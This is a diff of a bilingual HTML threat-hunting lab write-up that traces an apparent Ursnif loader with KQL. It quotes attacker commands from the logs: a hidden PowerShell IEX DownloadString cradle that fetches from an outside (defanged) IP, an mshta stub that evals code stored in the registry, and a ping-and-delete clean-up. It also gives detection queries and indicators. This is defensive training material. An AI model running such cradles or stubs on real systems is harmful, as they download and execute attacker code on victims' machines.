@@ -175,8 +175,8 @@ svg text{paint-order:stroke;stroke:var(--bg);stroke-width:5px;stroke-linejoin:ro
    <article class="lab" style="--c:var(--blue)">
     <div class="lh"><span class="lb">TH</span><h3><a href="#lab-threat-hunt-kql"><span class="en">Hunting a loader from a signed binary to its C2 with KQL</span><span class="es">Cazando un loader con KQL, del binario firmado a su C2</span></a></h3></div>
     <p class="lk"><span class="en">Threat hunting, December 2026</span><span class="es">Threat hunting, diciembre de 2026</span></p>
-    <p class="sm en">A DLL run by regsvr32, code hidden in the registry and run by mshta, a second stage in memory, domain discovery and two kinds of C2, traced across EDR, Sysmon and Zeek in KQL.</p>
-    <p class="sm es">Una DLL ejecutada por regsvr32, código escondido en el registro y ejecutado por mshta, una segunda etapa en memoria, reconocimiento del dominio y dos tipos de C2, seguidos en EDR, Sysmon y Zeek con KQL.</p>
+    <p class="sm en">Full write-up: a DLL run by regsvr32, code hidden in the registry and run by mshta, a second stage in memory, domain discovery and two kinds of C2, with the KQL, timeline, indicators and a detection rule.</p>
+    <p class="sm es">Write-up completo: una DLL ejecutada por regsvr32, código escondido en el registro y ejecutado por mshta, una segunda etapa en memoria, reconocimiento del dominio y dos tipos de C2, con el KQL, la línea de tiempo, los indicadores y una regla de detección.</p>
     <div class="mini" aria-hidden="true"><i></i><i></i><i></i><i></i><i></i><i></i></div>
     <span class="go"><span class="en">Read the notes →</span><span class="es">Leer las notas →</span></span>
    </article>
@@ -519,21 +519,21 @@ svg text{paint-order:stroke;stroke:var(--bg);stroke-width:5px;stroke-linejoin:ro
 <header class="band head">
  <div class="wrap">
   <a class="back" href="#labs">← <span class="en">All lab notes</span><span class="es">Todos los laboratorios</span></a>
-  <p class="kind"><span class="bd">TH</span><span class="en">Lab notes, threat hunting</span><span class="es">Notas de laboratorio, threat hunting</span></p>
+  <p class="kind"><span class="bd">TH</span><span class="en">Lab write-up, threat hunting</span><span class="es">Write-up de laboratorio, threat hunting</span></p>
   <h2 class="lt"><span class="en">Hunting a loader from a signed binary to its C2 with KQL</span><span class="es">Cazando un loader con KQL, del binario firmado a su C2</span></h2>
-  <p class="lead en">One workstation, three log sources and no alert to start from. I followed a DLL run by a signed Windows binary, code hidden in the registry, a second stage pulled into memory, a burst of domain discovery and two kinds of C2 traffic, one KQL query at a time.</p>
-  <p class="lead es">Un equipo, tres fuentes de logs y ninguna alerta de partida. Seguí una DLL ejecutada por un binario firmado de Windows, código escondido en el registro, una segunda etapa cargada en memoria, una ráfaga de reconocimiento del dominio y dos tipos de tráfico de C2, una consulta KQL a la vez.</p>
+  <p class="lead en">One workstation, three log sources and no alert to start from. A user ran a downloaded DLL through a signed Windows binary. Over the next day I followed code hidden in the registry, a second stage pulled into memory, a burst of domain discovery and two kinds of C2 traffic, one KQL query at a time. The chain matches Ursnif/Gozi as the loader handing off to a Cobalt Strike-style second stage.</p>
+  <p class="lead es">Un equipo, tres fuentes de logs y ninguna alerta de partida. Un usuario ejecutó una DLL descargada a través de un binario firmado de Windows. A lo largo del día siguiente seguí código escondido en el registro, una segunda etapa cargada en memoria, una ráfaga de reconocimiento del dominio y dos tipos de tráfico de C2, una consulta KQL a la vez. La cadena encaja con Ursnif/Gozi como loader que entrega una segunda etapa tipo Cobalt Strike.</p>
   <dl class="meta">
    <div><dt><span class="en">When</span><span class="es">Cuándo</span></dt><dd><span class="en">December 2026</span><span class="es">Diciembre de 2026</span></dd></div>
-   <div><dt><span class="en">Setting</span><span class="es">Contexto</span></dt><dd><span class="en">Training lab, CCDL1 prep</span><span class="es">Laboratorio de práctica, preparación CCDL1</span></dd></div>
-   <div><dt><span class="en">Evidence</span><span class="es">Evidencia</span></dt><dd><span class="en">EDR process events, Sysmon, Zeek, KQL</span><span class="es">Eventos de proceso del EDR, Sysmon, Zeek, KQL</span></dd></div>
-   <div><dt>ATT&amp;CK</dt><dd>T1204.002, T1218.010, T1070.004, T1027.011, T1218.005, T1059.001, T1218.011, T1482, T1071.001</dd></div>
+   <div><dt><span class="en">Setting</span><span class="es">Contexto</span></dt><dd><span class="en">Threat hunting training lab</span><span class="es">Laboratorio de práctica de threat hunting</span></dd></div>
+   <div><dt><span class="en">Evidence</span><span class="es">Evidencia</span></dt><dd><span class="en">EDR process events, Sysmon, Zeek, queried in KQL</span><span class="es">Eventos de proceso del EDR, Sysmon y Zeek, consultados con KQL</span></dd></div>
+   <div><dt>ATT&amp;CK</dt><dd>T1204.002, T1218.010, T1070.004, T1112, T1027.011, T1218.005, T1059.001, T1105, T1218.011, T1082, T1018, T1482, T1016, T1033, T1074.001, T1071.001, T1001.003</dd></div>
   </dl>
   <ol class="route" style="--n:6">
-   <li><span class="en">Proxy execution</span><span class="es">Proxy execution</span><small><span class="en">EDR process events</span><span class="es">eventos de proceso</span></small></li>
+   <li><span class="en">Proxy execution</span><span class="es">Proxy execution</span><small>regsvr32</small></li>
    <li><span class="en">Clean-up</span><span class="es">Limpieza</span><small>cmd, ping, del</small></li>
    <li><span class="en">Registry stage</span><span class="es">Etapa en el registro</span><small>mshta</small></li>
-   <li><span class="en">Second stage</span><span class="es">Segunda etapa</span><small>PowerShell, CyberChef</small></li>
+   <li><span class="en">Second stage</span><span class="es">Segunda etapa</span><small>PowerShell, rundll32</small></li>
    <li><span class="en">Discovery</span><span class="es">Reconocimiento</span><small>nltest, whoami</small></li>
    <li>C2<small>Zeek, Sysmon ID 3</small></li>
   </ol>
@@ -542,63 +542,124 @@ svg text{paint-order:stroke;stroke:var(--bg);stroke-width:5px;stroke-linejoin:ro
 <main class="band">
  <div class="wrap body">
   <section>
+   <h2><span class="en">Timeline</span><span class="es">Línea de tiempo</span></h2>
+   <p class="en">Two days on one host, <code>DESKTOP1</code> (192.168.56.95), user <code>User1</code>. Times are as the lab logged them.</p>
+   <p class="es">Dos días en un solo equipo, <code>DESKTOP1</code> (192.168.56.95), usuario <code>User1</code>. Las horas son las que registró el lab.</p>
+   <div class="scroll"><table>
+    <thead><tr><th><span class="en">When</span><span class="es">Cuándo</span></th><th><span class="en">What happened</span><span class="es">Qué pasó</span></th><th><span class="en">Source</span><span class="es">Fuente</span></th></tr></thead>
+    <tbody>
+     <tr><td>2023-07-04 20:19:08</td><td><span class="en"><code>regsvr32.exe /s</code> loads a DLL from <code>C:\Users\User1\Downloads\</code></span><span class="es"><code>regsvr32.exe /s</code> carga una DLL desde <code>C:\Users\User1\Downloads\</code></span></td><td>EDR</td></tr>
+     <tr><td><span class="en">Seconds later</span><span class="es">Segundos después</span></td><td><span class="en"><code>cmd.exe /C ping localhost -n 5 &amp;&amp; del</code> deletes the DLL</span><span class="es"><code>cmd.exe /C ping localhost -n 5 &amp;&amp; del</code> borra la DLL</span></td><td>EDR</td></tr>
+     <tr><td><span class="en">About a minute later</span><span class="es">Cerca de un minuto después</span></td><td><span class="en"><code>mshta.exe</code> runs an inline <code>about:</code> script that reads code from the registry and starts PowerShell</span><span class="es"><code>mshta.exe</code> ejecuta un script inline <code>about:</code> que lee código del registro y lanza PowerShell</span></td><td>EDR</td></tr>
+     <tr><td>2023-07-04 20:20:32</td><td><span class="en">First HTTP check-ins to the loader's C2 with <code>/jerry/...</code> paths</span><span class="es">Primeros check-ins HTTP al C2 del loader con rutas <code>/jerry/...</code></span></td><td>Zeek</td></tr>
+     <tr><td>2023-07-05 11:47:53</td><td><span class="en"><code>explorer.exe</code> starts a hidden PowerShell that downloads and runs a script in memory</span><span class="es"><code>explorer.exe</code> lanza un PowerShell oculto que descarga y ejecuta un script en memoria</span></td><td>EDR</td></tr>
+     <tr><td>2023-07-05 11:49:17</td><td><span class="en">That PowerShell starts <code>rundll32.exe</code></span><span class="es">Ese PowerShell lanza <code>rundll32.exe</code></span></td><td>EDR</td></tr>
+     <tr><td>2023-07-05 11:49:43 – 11:55:20</td><td><span class="en">Discovery from the same PowerShell: <code>systeminfo</code>, <code>nltest</code>, <code>ipconfig</code>, <code>whoami</code>, ping to the DC</span><span class="es">Reconocimiento desde el mismo PowerShell: <code>systeminfo</code>, <code>nltest</code>, <code>ipconfig</code>, <code>whoami</code>, ping al DC</span></td><td>EDR</td></tr>
+     <tr><td><span class="en">After that</span><span class="es">Después</span></td><td><span class="en">Periodic beacons whose paths imitate jQuery files</span><span class="es">Beacons periódicos cuyas rutas imitan archivos de jQuery</span></td><td>Zeek</td></tr>
+    </tbody>
+   </table></div>
+  </section>
+
+  <section>
    <h2><span class="en">How I worked through it</span><span class="es">Cómo lo trabajé</span></h2>
+   <p class="en">Three tables: <code>logs_edr_CL</code> for process events, <code>logs_system_red_CL</code> for Sysmon and <code>logs_network_red_CL</code> for Zeek. The queries below are the ones that ran in the lab's engine.</p>
+   <p class="es">Tres tablas: <code>logs_edr_CL</code> para eventos de proceso, <code>logs_system_red_CL</code> para Sysmon y <code>logs_network_red_CL</code> para Zeek. Las consultas de abajo son las que corrieron en el motor del lab.</p>
    <div class="stages">
     <div class="st">
-     <h3><span class="en">A DLL run by a signed binary</span><span class="es">Una DLL ejecutada por un binario firmado</span></h3>
-     <p class="en">The first command line I found deleted a DLL from the user's <code>Downloads</code> folder, so I took the file name and searched every process command line for it. That gave the real execution: <code>regsvr32.exe /s</code> loading the DLL. Regsvr32 is signed by Microsoft, so the attacker's code ran inside a trusted process. The <code>/s</code> switch hides the confirmation box.</p>
-     <p class="es">La primera línea de comandos que encontré borraba una DLL de la carpeta <code>Downloads</code> del usuario, así que tomé el nombre del archivo y lo busqué en todas las líneas de comandos. Eso dio la ejecución real: <code>regsvr32.exe /s</code> cargando la DLL. Regsvr32 está firmado por Microsoft, así que el código del atacante corrió dentro de un proceso de confianza. El <code>/s</code> oculta la ventana de confirmación.</p>
-     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>edr_process
-| where process_command_line contains "&lt;dll name&gt;"
-| project timestamp, process_name, process_pid, process_command_line, process_parent_name
+     <h3><span class="en">1. A DLL run by a signed binary</span><span class="es">1. Una DLL ejecutada por un binario firmado</span></h3>
+     <p class="en">The first suspicious command line I found deleted <code>b565aa423ca4ba6e8c6b208c22e5b056.dll</code> from <code>Downloads</code>. I searched every command line for that name and found the real execution: <code>regsvr32.exe /s</code> loading it. Regsvr32 is signed by Microsoft, so the code ran inside a trusted process (T1218.010), and <code>/s</code> hides the confirmation box. A file named as an MD5-style hash is a common dropper habit.</p>
+     <p class="es">La primera línea de comandos sospechosa que encontré borraba <code>b565aa423ca4ba6e8c6b208c22e5b056.dll</code> de <code>Downloads</code>. Busqué ese nombre en todas las líneas de comandos y encontré la ejecución real: <code>regsvr32.exe /s</code> cargándola. Regsvr32 está firmado por Microsoft, así que el código corrió dentro de un proceso de confianza (T1218.010), y <code>/s</code> oculta la ventana de confirmación. Un archivo con nombre de hash tipo MD5 es una costumbre habitual de los droppers.</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>logs_edr_CL
+| where process_command_line contains "b565aa423ca4ba6e8c6b208c22e5b056"
+| project timestamp, process_name, process_pid, process_command_line, process_parent_name, process_parent_pid
 | order by timestamp asc</pre></div>
     </div>
     <div class="st">
-     <h3><span class="en">Clean-up</span><span class="es">Limpieza</span></h3>
-     <p class="en">Right after the DLL ran, <code>cmd.exe /C ping localhost -n 5 &amp;&amp; del "&lt;path&gt;"</code> removed it. Pinging localhost five times is a home-made sleep of about four seconds, long enough for the loading process to let go of the file. The file was gone from disk, but the process event stayed.</p>
-     <p class="es">Justo después de que corriera la DLL, <code>cmd.exe /C ping localhost -n 5 &amp;&amp; del "&lt;ruta&gt;"</code> la borró. Hacer ping cinco veces a localhost es un sleep casero de unos cuatro segundos, lo justo para que el proceso que la cargó suelte el archivo. El archivo desapareció del disco, pero el evento de proceso quedó.</p>
+     <h3><span class="en">2. Clean-up</span><span class="es">2. Limpieza</span></h3>
+     <p class="en">Right after the DLL ran:</p>
+     <p class="es">Justo después de que corriera la DLL:</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>"C:\Windows\System32\cmd.exe" /C ping localhost -n 5 &amp;&amp; del "C:\Users\User1\Downloads\b565aa423ca4ba6e8c6b208c22e5b056.dll"</pre></div>
+     <p class="en">Five pings to localhost are a home-made sleep of about four seconds, enough for regsvr32 to let go of the file before <code>del</code> removes it (T1070.004). The file left the disk, but the process event stayed in the EDR.</p>
+     <p class="es">Cinco pings a localhost son un sleep casero de unos cuatro segundos, suficiente para que regsvr32 suelte el archivo antes de que <code>del</code> lo borre (T1070.004). El archivo salió del disco, pero el evento de proceso quedó en el EDR.</p>
     </div>
     <div class="st">
-     <h3><span class="en">Code kept in the registry</span><span class="es">Código guardado en el registro</span></h3>
-     <p class="en"><code>mshta.exe</code> was started with no file at all. Its argument began with the <code>about:</code> URI scheme and carried a tiny HTA: it shrank its own window, read a registry value with <code>WScript.Shell.RegRead</code> and passed the result to <code>eval</code>. The script was inline and the real code lived in the registry. To get the key path I had to undo the JavaScript escaping, where every <code>\\</code> is one backslash, and drop the value name at the end. A random GUID under <code>HKCU\Software\AppDataLow\Software\Microsoft\</code> is a pattern I now associate with Ursnif/Gozi.</p>
-     <p class="es"><code>mshta.exe</code> arrancó sin ningún archivo. Su argumento empezaba con el esquema URI <code>about:</code> y traía una HTA mínima: achicaba su propia ventana, leía un valor del registro con <code>WScript.Shell.RegRead</code> y le pasaba el resultado a <code>eval</code>. El script era inline y el código real vivía en el registro. Para sacar la ruta de la clave tuve que deshacer el escapado de JavaScript, donde cada <code>\\</code> es una sola barra, y quitar el nombre del valor del final. Un GUID aleatorio bajo <code>HKCU\Software\AppDataLow\Software\Microsoft\</code> es un patrón que ahora asocio con Ursnif/Gozi.</p>
+     <h3><span class="en">3. Code kept in the registry</span><span class="es">3. Código guardado en el registro</span></h3>
+     <p class="en">The script host ran with no file on disk:</p>
+     <p class="es">El script host corrió sin ningún archivo en disco:</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>"C:\Windows\System32\mshta.exe" "about:&lt;hta:application&gt;&lt;script&gt;Vsde='wscript.shell';resizeTo(0,2);eval(new ActiveXObject(Vsde).regread('HKCU\\\Software\\AppDataLow\\Software\\Microsoft\\98A2C439-17C5-8A1F-614C-3B5E25409F72\\\ToolAbout'));if(!window.flag)close()&lt;/script&gt;"</pre></div>
+     <p class="en">The <code>about:</code> URI scheme carries a tiny HTA inline (T1218.005). <code>resizeTo(0,2)</code> hides the window, <code>RegRead</code> pulls a value from the registry and <code>eval</code> runs it, so the real code lived in the registry (T1027.011, T1112). Undoing the JavaScript escaping, where each <code>\\</code> is one backslash, and dropping the value name <code>ToolAbout</code> gives the key <code>HKCU\Software\AppDataLow\Software\Microsoft\98A2C439-17C5-8A1F-614C-3B5E25409F72</code>. A random GUID under <code>AppDataLow\Software\Microsoft</code> is a known Ursnif/Gozi trait; <code>AppDataLow</code> is writable even from low-integrity processes.</p>
+     <p class="es">El esquema URI <code>about:</code> lleva una HTA mínima inline (T1218.005). <code>resizeTo(0,2)</code> oculta la ventana, <code>RegRead</code> saca un valor del registro y <code>eval</code> lo ejecuta, así que el código real vivía en el registro (T1027.011, T1112). Deshaciendo el escapado de JavaScript, donde cada <code>\\</code> es una sola barra, y quitando el nombre del valor <code>ToolAbout</code>, queda la clave <code>HKCU\Software\AppDataLow\Software\Microsoft\98A2C439-17C5-8A1F-614C-3B5E25409F72</code>. Un GUID aleatorio bajo <code>AppDataLow\Software\Microsoft</code> es un rasgo conocido de Ursnif/Gozi; <code>AppDataLow</code> es escribible incluso desde procesos de baja integridad.</p>
     </div>
     <div class="st">
-     <h3><span class="en">The second stage</span><span class="es">La segunda etapa</span></h3>
-     <p class="en">A PowerShell started with <code>-nop -w hidden</code> ran <code>IEX ((New-Object Net.WebClient).DownloadString(...))</code>: download a script as text and run it in memory, never touching disk. Another one came Base64-encoded. PowerShell's <code>-EncodedCommand</code> is UTF-16LE, so in CyberChef it takes From Base64 and then Decode text with UTF-16LE; From Base64 alone prints letters separated by dots. I walked up the tree by parent PID until I reached the process that started it, and then down to its children: the first one was <code>rundll32.exe</code>, a common host for an injected beacon.</p>
-     <p class="es">Un PowerShell arrancado con <code>-nop -w hidden</code> ejecutaba <code>IEX ((New-Object Net.WebClient).DownloadString(...))</code>: descargar un script como texto y ejecutarlo en memoria, sin tocar el disco. Otro venía codificado en Base64. El <code>-EncodedCommand</code> de PowerShell es UTF-16LE, así que en CyberChef lleva From Base64 y después Decode text con UTF-16LE; con From Base64 solo salen letras separadas por puntos. Subí por el árbol usando el PID del padre hasta el proceso que lo lanzó, y después bajé a sus hijos: el primero fue <code>rundll32.exe</code>, un anfitrión habitual para un beacon inyectado.</p>
-     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>// who started this process
-edr_process
-| where process_pid == &lt;PID&gt; and host_name == "&lt;host&gt;"
-| project timestamp, process_name, process_command_line, process_parent_name, process_parent_pid
+     <h3><span class="en">4. The second stage</span><span class="es">4. La segunda etapa</span></h3>
+     <p class="en">The next morning a hidden PowerShell downloaded a script and ran it in memory (T1059.001, T1105):</p>
+     <p class="es">La mañana siguiente un PowerShell oculto descargó un script y lo ejecutó en memoria (T1059.001, T1105):</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('hxxp://152.89.198[.]29:80/ASkaIL'))"</pre></div>
+     <p class="en"><code>DownloadString</code> fetches the script as text and <code>IEX</code> (Invoke-Expression) runs it; <code>-nop</code> skips the profile and <code>-w hidden</code> hides the window. A short random path like <code>/ASkaIL</code> is typical of a stager. Another PowerShell carried its command Base64-encoded. <code>-EncodedCommand</code> is UTF-16LE, so CyberChef needs From Base64 and then Decode text with UTF-16LE; From Base64 alone prints letters separated by dots. It decoded to another cradle, pointing at <code>hxxps://173-44-141-47.nip[.]io/edd30e</code>. <code>nip.io</code> resolves a name like <code>a-b-c-d.nip.io</code> to the IP <code>a.b.c.d</code>, which gives an attacker an HTTPS hostname without registering a domain.</p>
+     <p class="es"><code>DownloadString</code> trae el script como texto e <code>IEX</code> (Invoke-Expression) lo ejecuta; <code>-nop</code> salta el perfil y <code>-w hidden</code> oculta la ventana. Una ruta corta y aleatoria como <code>/ASkaIL</code> es típica de un stager. Otro PowerShell traía su comando en Base64. <code>-EncodedCommand</code> es UTF-16LE, así que en CyberChef hace falta From Base64 y después Decode text con UTF-16LE; con From Base64 solo salen letras separadas por puntos. Decodificado era otro cradle, apuntando a <code>hxxps://173-44-141-47.nip[.]io/edd30e</code>. <code>nip.io</code> resuelve un nombre como <code>a-b-c-d.nip.io</code> a la IP <code>a.b.c.d</code>, lo que le da al atacante un nombre con HTTPS sin registrar un dominio.</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>// CyberChef recipe for -EncodedCommand
+From_Base64('A-Za-z0-9+/=',true,false)
+Decode_text('UTF-16LE (1200)')
+
+// find encoded PowerShell ("aQBlAHgA" is "iex" in Base64 UTF-16LE)
+logs_edr_CL
+| where process_name =~ "powershell.exe"
+| where process_command_line has_any ("-enc", "EncodedCommand", "aQBlAHgA")
+| project timestamp, process_pid, process_command_line, process_parent_name, process_parent_pid
+| order by timestamp asc</pre></div>
+     <p class="en">To see where the cradle came from and what it did, I walked the tree by PID. Its parent was <code>explorer.exe</code>, and its first child, at 11:49:17, was <code>rundll32.exe</code>, a common sacrificial process for an injected beacon (T1218.011). Ursnif is known to inject into Explorer, which would explain a hidden download cradle with Explorer as its parent; I record that as a likely explanation, not something the logs proved.</p>
+     <p class="es">Para ver de dónde salía el cradle y qué hacía, recorrí el árbol por PID. Su padre era <code>explorer.exe</code> y su primer hijo, a las 11:49:17, fue <code>rundll32.exe</code>, un proceso sacrificial habitual para un beacon inyectado (T1218.011). Ursnif es conocido por inyectarse en Explorer, lo que explicaría un cradle de descarga oculto con Explorer como padre; lo dejo como explicación probable, no como algo que los logs probaron.</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>// who started it
+logs_edr_CL
+| where process_name =~ "powershell.exe" and process_pid == 3544
+| project timestamp, host_name, process_command_line, process_parent_name, process_parent_pid, process_parent_command_line
 
 // what it started
-edr_process
-| where process_parent_pid == &lt;PID&gt;
-| project timestamp, process_name, process_pid, process_command_line
-| order by timestamp asc
-
-// CyberChef recipe for -EncodedCommand
-From_Base64('A-Za-z0-9+/=',true,false)
-Decode_text('UTF-16LE (1200)')</pre></div>
+logs_edr_CL
+| where process_parent_name contains "powershell.exe"
+| project timestamp, host_name, process_name, process_command_line, process_parent_pid
+| order by timestamp asc</pre></div>
     </div>
     <div class="st">
-     <h3><span class="en">Discovery</span><span class="es">Reconocimiento</span></h3>
-     <p class="en">In about six minutes the same PowerShell started <code>systeminfo</code>, <code>nltest /dclist:</code>, <code>nltest /domain_trusts</code>, <code>ipconfig /all</code>, <code>whoami /all</code> and a ping to the domain controller. Another command appended <code>driverquery</code> output to a file in <code>%TEMP%</code> with <code>&gt;&gt;</code>, collecting everything in one place before sending it out. Many commands with the same parent in a short window is the pattern; no single command is unusual on its own.</p>
-     <p class="es">En unos seis minutos el mismo PowerShell lanzó <code>systeminfo</code>, <code>nltest /dclist:</code>, <code>nltest /domain_trusts</code>, <code>ipconfig /all</code>, <code>whoami /all</code> y un ping al controlador de dominio. Otro comando añadía con <code>&gt;&gt;</code> la salida de <code>driverquery</code> a un archivo en <code>%TEMP%</code>, juntándolo todo antes de enviarlo. El patrón es muchos comandos con el mismo padre en poco tiempo; ninguno es raro por sí solo.</p>
+     <h3><span class="en">5. Discovery</span><span class="es">5. Reconocimiento</span></h3>
+     <p class="en">In under six minutes the same PowerShell ran:</p>
+     <p class="es">En menos de seis minutos el mismo PowerShell ejecutó:</p>
+     <div class="scroll"><table>
+      <thead><tr><th><span class="en">Command</span><span class="es">Comando</span></th><th>ATT&amp;CK</th><th><span class="en">What it tells the attacker</span><span class="es">Qué le dice al atacante</span></th></tr></thead>
+      <tbody>
+       <tr><td><code>systeminfo</code></td><td>T1082</td><td><span class="en">Windows build, patches, domain</span><span class="es">Versión de Windows, parches, dominio</span></td></tr>
+       <tr><td><code>nltest /dclist:</code></td><td>T1018</td><td><span class="en">Domain controllers</span><span class="es">Controladores de dominio</span></td></tr>
+       <tr><td><code>nltest /domain_trusts</code></td><td>T1482</td><td><span class="en">Trusts, the path to other domains</span><span class="es">Confianzas, el camino a otros dominios</span></td></tr>
+       <tr><td><code>ipconfig /all</code></td><td>T1016</td><td><span class="en">Network, DNS servers</span><span class="es">Red, servidores DNS</span></td></tr>
+       <tr><td><code>whoami /all</code></td><td>T1033</td><td><span class="en">User, groups, privileges</span><span class="es">Usuario, grupos, privilegios</span></td></tr>
+       <tr><td><code>ping DC.domain.local</code></td><td>T1018</td><td><span class="en">Whether the DC is reachable</span><span class="es">Si el DC responde</span></td></tr>
+       <tr><td><code>driverquery &gt;&gt; %TEMP%\4FCE.bin1</code></td><td>T1082, T1074.001</td><td><span class="en">Drivers (EDR, VM), saved to a staging file</span><span class="es">Drivers (EDR, VM), guardados en un archivo de staging</span></td></tr>
+      </tbody>
+     </table></div>
+     <p class="en">No single command is unusual. The pattern is the burst: many of them from one parent in a few minutes, the same set seen after Ursnif, Qakbot or IcedID infections when a human operator takes over.</p>
+     <p class="es">Ningún comando es raro por sí solo. El patrón es la ráfaga: muchos desde un mismo padre en pocos minutos, el mismo set que se ve tras infecciones de Ursnif, Qakbot o IcedID cuando entra un operador humano.</p>
     </div>
     <div class="st">
-     <h3><span class="en">Two kinds of C2</span><span class="es">Dos tipos de C2</span></h3>
-     <p class="en">Zeek HTTP showed two families of requests. The loader's had a fixed first folder, then Base64 chopped into fake folders, with <code>_2F</code> standing for <code>/</code>, <code>_2B</code> for <code>+</code> and a made-up file extension at the end. The beacon's were short paths repeated at a steady rhythm, named after a JavaScript library so they look like a page loading a script. Counting requests by path and destination separated them. For the connection outside the web ports I switched to Sysmon Event ID 3, which names the process behind each connection.</p>
-     <p class="es">Zeek HTTP mostraba dos familias de peticiones. Las del loader tenían una primera carpeta fija, después Base64 troceado en carpetas falsas, con <code>_2F</code> en lugar de <code>/</code>, <code>_2B</code> en lugar de <code>+</code> y una extensión inventada al final. Las del beacon eran rutas cortas repetidas a ritmo constante, con nombre de librería JavaScript para que parezcan una página cargando un script. Contar peticiones por ruta y destino las separó. Para la conexión fuera de los puertos web pasé al Event ID 3 de Sysmon, que dice qué proceso hay detrás de cada conexión.</p>
+     <h3><span class="en">6. Two kinds of C2</span><span class="es">6. Dos tipos de C2</span></h3>
+     <p class="en">Counting Zeek HTTP requests by path and destination split the traffic in two. The loader's check-ins went to <code>91.212.166[.]44</code> on port 80 a minute after the DLL ran, with paths like this one:</p>
+     <p class="es">Contar las peticiones HTTP de Zeek por ruta y destino separó el tráfico en dos. Los check-ins del loader fueron a <code>91.212.166[.]44</code> por el puerto 80 un minuto después de que corriera la DLL, con rutas como esta:</p>
+     <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>/jerry/eLfP9iPyjf2/bs439BI5dwxob2/PO_2B_2B26pmkfU5EjcQ7/.../KfjF0AGM/XSqen.bob</pre></div>
+     <p class="en">A fixed first folder, then Base64 chopped into fake folders, with <code>_2F</code> for <code>/</code>, <code>_2B</code> for <code>+</code> and a made-up extension at the end: the classic Ursnif URI, with bot data encrypted inside it (T1132.001). The other family was short paths repeated at a steady rhythm and named like jQuery files, so the beacon looks like a page loading a library (T1001.003). For connections outside the web ports I moved to Sysmon Event ID 3, which names the process behind each connection.</p>
+     <p class="es">Una primera carpeta fija, después Base64 troceado en carpetas falsas, con <code>_2F</code> en lugar de <code>/</code>, <code>_2B</code> en lugar de <code>+</code> y una extensión inventada al final: la URI clásica de Ursnif, con datos del bot cifrados dentro (T1132.001). La otra familia eran rutas cortas repetidas a ritmo constante y con nombre de archivos de jQuery, para que el beacon parezca una página cargando una librería (T1001.003). Para las conexiones fuera de los puertos web pasé al Event ID 3 de Sysmon, que dice qué proceso hay detrás de cada conexión.</p>
      <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>// beacons: the same path again and again
-zeek_logs
-| where source_ip == "&lt;host ip&gt;" and event_dataset == "zeek.http"
+logs_network_red_CL
+| where source_ip == "192.168.56.95"
+| where event_dataset == "zeek.http"
 | summarize count() by url_path, destination_ip
 | order by count_ desc
 
+// one IOC across every column of a table
+logs_network_red_CL
+| where * has "&lt;indicator&gt;"
+| take 100
+
 // connections to public IPs outside the web ports
-sysmon_logs
+logs_system_red_CL
 | where event_code == 3
 | where not(ipv4_is_private(destination_ip))
 | where destination_port !in (80, 443)
@@ -609,13 +670,31 @@ sysmon_logs
   </section>
 
   <section>
+   <h2><span class="en">Indicators</span><span class="es">Indicadores</span></h2>
+   <p class="en">Defanged. From a training lab, kept here as seeds for hunting practice.</p>
+   <p class="es">Neutralizados. Salen de un laboratorio de práctica y los guardo como semillas para practicar hunting.</p>
+   <div class="scroll"><table>
+    <thead><tr><th><span class="en">Type</span><span class="es">Tipo</span></th><th><span class="en">Value</span><span class="es">Valor</span></th><th><span class="en">Role</span><span class="es">Papel</span></th></tr></thead>
+    <tbody>
+     <tr><td><span class="en">File</span><span class="es">Archivo</span></td><td><code>b565aa423ca4ba6e8c6b208c22e5b056.dll</code></td><td><span class="en">Initial DLL, deleted after running</span><span class="es">DLL inicial, borrada tras ejecutarse</span></td></tr>
+     <tr><td><span class="en">Registry</span><span class="es">Registro</span></td><td><code>HKCU\Software\AppDataLow\Software\Microsoft\98A2C439-17C5-8A1F-614C-3B5E25409F72</code></td><td><span class="en">Stored code read by mshta (value <code>ToolAbout</code>)</span><span class="es">Código guardado que lee mshta (valor <code>ToolAbout</code>)</span></td></tr>
+     <tr><td>IP</td><td><code>91.212.166[.]44</code></td><td><span class="en">Loader C2 over HTTP, <code>/jerry/</code> paths</span><span class="es">C2 del loader por HTTP, rutas <code>/jerry/</code></span></td></tr>
+     <tr><td>URL</td><td><code>hxxp://152.89.198[.]29:80/ASkaIL</code></td><td><span class="en">Second-stage download</span><span class="es">Descarga de la segunda etapa</span></td></tr>
+     <tr><td>URL</td><td><code>hxxps://173-44-141-47.nip[.]io/edd30e</code></td><td><span class="en">Encoded PowerShell download</span><span class="es">Descarga del PowerShell codificado</span></td></tr>
+     <tr><td><span class="en">File</span><span class="es">Archivo</span></td><td><code>%TEMP%\4FCE.bin1</code></td><td><span class="en">Staged discovery output</span><span class="es">Salida del reconocimiento en staging</span></td></tr>
+    </tbody>
+   </table></div>
+  </section>
+
+  <section>
    <h2><span class="en">What tripped me up</span><span class="es">Dónde me trabé</span></h2>
    <div class="trip">
-    <div><b><span class="en">The clean-up looked like the attack</span><span class="es">La limpieza parecía el ataque</span></b><p class="en">I first gave <code>cmd.exe</code> as the binary that ran the DLL. It only deleted it. The question said "runs a DLL", so the answer was the process that had the DLL as something to execute, not as something to remove.</p><p class="es">Primero di <code>cmd.exe</code> como el binario que ejecutó la DLL. Solo la borraba. La pregunta decía "runs a DLL", así que la respuesta era el proceso que tenía la DLL como algo que ejecutar, no como algo que borrar.</p></div>
-    <div><b><span class="en">A parent from the wrong day</span><span class="es">Un padre del día equivocado</span></b><p class="en">The PowerShell I traced back to <code>explorer.exe</code> ran the morning after the DLL. When a question says "after X", I now start from X's timestamp instead of from the first match I find.</p><p class="es">El PowerShell que rastreé hasta <code>explorer.exe</code> corrió la mañana siguiente a la DLL. Cuando una pregunta dice "después de X", ahora parto de la hora de X y no de la primera coincidencia que encuentro.</p></div>
